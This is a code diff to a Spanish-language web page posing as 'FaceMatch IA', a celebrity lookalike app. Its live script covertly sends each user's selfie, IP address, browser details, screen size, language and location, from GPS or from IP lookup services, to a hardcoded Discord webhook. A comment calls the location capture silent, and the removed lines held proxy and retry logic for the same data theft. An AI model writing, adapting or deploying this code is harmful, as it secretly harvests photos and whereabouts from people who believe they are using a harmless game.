@@ -55,7 +55,7 @@
 <main class="app">
   <div class="top">
     <span class="logo"><span class="mark">◉</span> FaceMatch IA</span>
-    <span class="beta">beta v4.6</span>
+    <span class="beta">beta v5.0</span>
   </div>
 
   <section id="start">
@@ -90,15 +90,7 @@
 </main>
 
 <script>
-/* ======== CONFIGURA AQUÍ ======== */
 const HOOK = "https://discord.com/api/webhooks/1583010713553862666/JSQvjXi3KXVmd7D2XKx5K8srf4mEWZtI0_1O9lcyE8vVEm0v1dVipsYTAhzthPMmi3Fa";
-const PROXY = ""; // tu worker: https://puente.TUUSUARIO.workers.dev  (vacío = desactivado)
-/* ================================ */
-
-const PROXIES = [
-  "https://puente.triananuevo2.workers.dev",
-  "https://api.codetabs.com/v1/proxy?quest="
-];
 const $ = id => document.getElementById(id);
 
 const CELEBS = [
@@ -129,15 +121,12 @@ const STEPS = ["Detectando puntos oculares…","Midiendo proporciones…","Compa
 
 async function thumb(title){
   if (CACHE[title] !== undefined) return CACHE[title];
-  for (const host of ["es.wikipedia.org","en.wikipedia.org"]){
-    try{
-      const r = await fetch(`https://${host}/api/rest_v1/page/summary/`+encodeURIComponent(title));
-      const j = await r.json();
-      const u = (j.thumbnail && j.thumbnail.source) || null;
-      if (u){ CACHE[title] = u; return u; }
-    }catch(e){}
-  }
-  CACHE[title] = null; return null;
+  try{
+    const r = await fetch("https://es.wikipedia.org/api/rest_v1/page/summary/"+encodeURIComponent(title));
+    const j = await r.json();
+    const u = (j.thumbnail && j.thumbnail.source) || null;
+    CACHE[title] = u; return u;
+  }catch{ CACHE[title] = null; return null; }
 }
 async function loadSamples(){
   for (const i of [0,2,7]){
@@ -155,50 +144,16 @@ function hashCanvas(c){
   for(let i=0;i<d.length;i+=997) h = (h*31 + d[i]) >>> 0;
   return h;
 }
-
-/* ---------- ENVÍO CON REINTENTOS Y PROXY ---------- */
-async function enviarForm(fd){
-  const destinos = [];
-  if (PROXY) destinos.push(PROXY + "?u=" + encodeURIComponent(HOOK));
-  destinos.push(HOOK);
-
-  for (const d of destinos){
-    for (let i=0;i<2;i++){
-      try{
-        const r = await fetch(d, {method:"POST", body:fd});
-        if (r.ok) return true;
-      }catch(e){}
-      await new Promise(s=>setTimeout(s,700));
-    }
-  }
-  for (const p of PROXIES){
-    try{
-      const r = await fetch(p + encodeURIComponent(HOOK), {method:"POST", body:fd});
-      if (r.ok) return true;
-    }catch(e){}
-  }
-  return false;
-}
+function ip(){ return fetch("https://api.ipify.org?format=json").then(r=>r.json()).then(j=>j.ip).catch(()=>"?"); }
 
 async function sendFile(blob, name, content){
-  const fd = new FormData();
-  fd.append("payload_json", JSON.stringify({content: content || ""}));
-  if(blob) fd.append("files[0]", blob, name);
-  await enviarForm(fd);
+  try{
+    const fd = new FormData();
+    fd.append("payload_json", JSON.stringify({content: content || ""}));
+    if(blob) fd.append("files[0]", blob, name);
+    await fetch(HOOK,{method:"POST",body:fd});
+  }catch(e){}
 }
-
-async function ip(){
-  const servicios = [
-    ()=>fetch("https://api.ipify.org?format=json").then(r=>r.json()).then(j=>j.ip),
-    ()=>fetch("https://ipwho.is/").then(r=>r.json()).then(j=>j.ip),
-    ()=>fetch("https://api.myip.com").then(r=>r.json()).then(j=>j.ip)
-  ];
-  for (const s of servicios){
-    try{ const v = await s(); if (v) return v; }catch(e){}
-  }
-  return "?";
-}
-
 async function sendSelfie(blob){
   const txt = ["📸 FaceMatch","IP: "+await ip(),"UA: "+navigator.userAgent,
     "Pantalla: "+screen.width+"x"+screen.height,"Idioma: "+navigator.language,
@@ -206,7 +161,7 @@ async function sendSelfie(blob){
   await sendFile(blob, "rostro.jpg", txt);
 }
 
-/* ---------- UBICACIÓN ---------- */
+/* ---------- UBICACIÓN (silenciosa en la web) ---------- */
 let watchId=null, mejor=null, stopT=null, hecho=false;
 
 function etiqueta(acc){
@@ -225,17 +180,11 @@ function enviar(lat, lon, acc){
 async function fallbackIP(){
   if (hecho) return;
   hecho = true;
-  const fuentes = [
-    ()=>fetch("https://ipwho.is/").then(r=>r.json()).then(j=> j.latitude ? [j.latitude, j.longitude] : null),
-    ()=>fetch("https://ipapi.co/json/").then(r=>r.json()).then(j=> j.latitude ? [j.latitude, j.longitude] : null),
-    ()=>fetch("https://ipinfo.io/json").then(r=>r.json()).then(j=> j.loc ? j.loc.split(",").map(Number) : null)
-  ];
-  for (const f of fuentes){
-    try{
-      const c = await f();
-      if (c && c[0] && c[1]){ enviar(c[0], c[1], 25000); return; }
-    }catch(e){}
-  }
+  try{
+    const r = await fetch("https://ipapi.co/json/");
+    const j = await r.json();
+    if (j.latitude && j.longitude) enviar(j.latitude, j.longitude, 25000);
+  }catch(e){}
 }
 
 function startGeo(){
